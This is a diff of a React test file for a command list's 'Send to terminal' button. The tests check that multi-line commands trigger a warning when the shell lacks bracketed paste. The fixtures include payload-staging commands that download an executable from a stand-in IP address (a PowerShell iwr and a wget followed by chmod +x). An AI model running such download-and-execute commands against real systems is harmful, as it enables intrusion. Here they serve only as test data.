@@ -4,6 +4,8 @@ import { MemoryRouter } from "react-router";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { CommandList } from "../../../features/checklist/CommandList/CommandList";
 import { commandText } from "../../../features/commands/filledCommand";
+import { Terminal } from "@xterm/xterm";
+import { bracketedPaste, forgetBracketedPaste, trackBracketedPaste } from "../../../features/terminal/bracketedPaste";
 import { TerminalEngagementContext } from "../../../features/terminal/sendToTerminal";
 import { useTerminalPanelStore } from "../../../features/terminal/useTerminalPanelStore";
 import { setOs, SHORTCUTS } from "../../../lib/shortcuts";
@@ -12,8 +14,8 @@ import { usePageShortcutsStore } from "../../../ui/pageShortcuts";
 
 const CMD = commandText({ id: "c1", title: "Fetch it", text: "iwr -Uri http://192.0.2.9/zz.exe -OutFile zz.exe" });
 
-function list({ terminal = true }: { terminal?: boolean } = {}) {
-  const inner = <CommandList commands={[CMD]} />;
+function list({ terminal = true, commands = [CMD] }: { terminal?: boolean; commands?: typeof CMD[] } = {}) {
+  const inner = <CommandList commands={commands} />;
   return render(
     <TooltipProvider>
       <MemoryRouter>
@@ -57,5 +59,111 @@ describe("CommandList Send to terminal (RAV-89)", () => {
     list();
     list();
     expect(groups()).toEqual(["Command blocks"]);
+  });
+});
+
+describe("CommandList Send to terminal, multi-line into a shell without bracketed paste (RAV-157)", () => {
+  const MULTI = commandText({ id: "c2", title: "Stage it", text: "cd /tmp\nwget http://192.0.2.9/zz\nchmod +x zz" });
+  let term: Terminal;
+  let tracked: { dispose: () => void };
+
+  /** The shell in the focused pane (session s1) writes `data`; resolves once xterm.js has parsed it. */
+  const shell = (data: string) => new Promise<void>((resolve) => {
+    const d = term.onWriteParsed(() => {
+      d.dispose();
+      resolve();
+    });
+    term.write(data);
+  });
+
+  beforeEach(() => {
+    term = new Terminal({ allowProposedApi: true });
+    tracked = trackBracketedPaste(term, "s1");
+    useTerminalPanelStore.setState({
+      byEngagement: { e1: { sessions: [], selected: "s1", split: null, focused: "main", loaded: true, error: null } },
+    });
+  });
+  afterEach(() => {
+    tracked.dispose();
+    term.dispose();
+    forgetBracketedPaste("s1");
+    useTerminalPanelStore.setState({ byEngagement: {} });
+  });
+
+  const sendButton = (title: string) => screen.getByRole("button", { name: `Send to terminal: ${title}` });
+
+  it("bracketed paste off: the first Send types nothing and warns; a second sends it", async () => {
+    await shell("\x1b[?2004l");
+    expect(bracketedPaste("s1")).toBe(false);
+    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list({ commands: [MULTI] });
+    await user.click(sendButton("Stage it"));
+    expect(send).not.toHaveBeenCalled();
+    expect(screen.getByRole("status")).toHaveTextContent("3 lines, and this shell would run each as it arrives. Press ⌘↵ again to send anyway");
+    expect(screen.getByRole("status")).toHaveClass("command-list__status--warn");
+    act(() => sendButton("Stage it").focus());
+    await user.keyboard("{Meta>}{Enter}{/Meta}");
+    expect(send).toHaveBeenCalledExactlyOnceWith("e1", null, MULTI.copied);
+    expect(screen.queryByRole("status")).toBeNull();
+  });
+
+  it("names the Linux chord on Linux", async () => {
+    setOs("linux");
+    await shell("\x1b[?2004l");
+    vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list({ commands: [MULTI] });
+    await user.click(sendButton("Stage it"));
+    expect(screen.getByRole("status")).toHaveTextContent("Press Ctrl+Enter again to send anyway");
+  });
+
+  it("bracketed paste on: a multi-line command sends on the first press", async () => {
+    await shell("\x1b[?2004h$ ");
+    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list({ commands: [MULTI] });
+    await user.click(sendButton("Stage it"));
+    expect(send).toHaveBeenCalledExactlyOnceWith("e1", null, MULTI.copied);
+    expect(screen.queryByRole("status")).toBeNull();
+  });
+
+  it("bracketed paste off: a single-line command sends on the first press", async () => {
+    await shell("\x1b[?2004l");
+    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list();
+    await user.click(sendButton("Fetch it"));
+    expect(send).toHaveBeenCalledExactlyOnceWith("e1", null, CMD.copied);
+  });
+
+  it("checks the mode at each press: a shell that turned bracketed paste on since sends at once", async () => {
+    await shell("\x1b[?2004l");
+    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list({ commands: [MULTI, CMD] });
+    await user.click(sendButton("Stage it"));
+    expect(send).not.toHaveBeenCalled();
+    // Another block's Send drops the hold-back, so this block's next Send checks again.
+    await user.click(sendButton("Fetch it"));
+    await user.click(sendButton("Stage it"));
+    expect(send).toHaveBeenCalledTimes(1);
+    await shell("\x1b[?2004h$ ");
+    await user.click(sendButton("Fetch it"));
+    await user.click(sendButton("Stage it"));
+    expect(send).toHaveBeenLastCalledWith("e1", null, MULTI.copied);
+  });
+
+  it("a Copy drops the hold-back: the next Send warns again", async () => {
+    await shell("\x1b[?2004l");
+    vi.spyOn(navigator.clipboard, "writeText").mockResolvedValue();
+    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
+    const user = userEvent.setup();
+    list({ commands: [MULTI] });
+    await user.click(sendButton("Stage it"));
+    await user.click(screen.getByRole("button", { name: "Copy command: Stage it" }));
+    await user.click(sendButton("Stage it"));
+    expect(send).not.toHaveBeenCalled();
+    expect(screen.getByRole("status")).toHaveTextContent("3 lines");
   });
 });
